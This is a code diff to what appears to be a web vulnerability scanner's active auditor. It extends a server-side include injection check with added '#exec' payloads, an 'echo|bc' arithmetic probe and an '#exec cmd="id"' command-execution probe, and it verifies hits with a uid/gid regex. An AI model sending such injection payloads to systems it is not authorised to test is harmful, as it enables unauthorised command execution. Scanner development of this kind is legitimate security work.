@@ -2980,12 +2980,23 @@ class ActiveAuditor:
         # ANY endpoint that merely reflects input, e.g. testasp's mined params — 16 phantom SSI.)
         a, b = 916337, 82609
         expected = str(a + b)                          # 998946 — unforgeable by reflection
-        r = await self.client.send(ip.mutate(f'<!--#exec cmd="expr {a} + {b}"-->'))
-        body = r.text or ""
-        if expected in body and str(a) not in body and str(b) not in body:
-            return [WebFinding("ssi", "high", ip.base.url, ip.name,
-                    f"SSI injection: an #exec directive was evaluated server-side "
-                    f"(expr {a}+{b} returned {expected}).", "ssi-exec", 0.9, verified=True)]
+        for payload, tech in ((f'<!--#exec cmd="expr {a} + {b}"-->', "ssi-exec-expr"),
+                              (f'<!--#exec cmd="echo {a}+{b}|bc"-->', "ssi-exec-bc")):
+            r = await self.client.send(ip.mutate(payload))
+            body = r.text or ""
+            if expected in body and str(a) not in body and str(b) not in body:
+                return [WebFinding("ssi", "high", ip.base.url, ip.name,
+                        f"SSI injection: an #exec directive was evaluated server-side "
+                        f"(expr {a}+{b} returned {expected}).", tech, 0.9, verified=True)]
+        # #exec cmd="id" -> command execution (RCE). uid=NN(name) gid=NN( is impossible to reflect,
+        # and must be ABSENT from the baseline (a page already showing an id string can't FP).
+        _ID_RE = re.compile(r'uid=\d+\([^)]+\)\s*gid=\d+\(')
+        r = await self.client.send(ip.mutate('<!--#exec cmd="id"-->'))
+        m = _ID_RE.search(r.text or "")
+        if m and not _ID_RE.search(base.text or ""):
+            return [WebFinding("ssi", "critical", ip.base.url, ip.name,
+                    f"SSI -> command execution: #exec cmd=\"id\" returned {m.group(0)[:60]} "
+                    f"(reflection-proof).", "ssi-exec-id", 0.95, verified=True)]
         return []
 
     # -- LDAP / XPath injection (error-based) --------------------------------
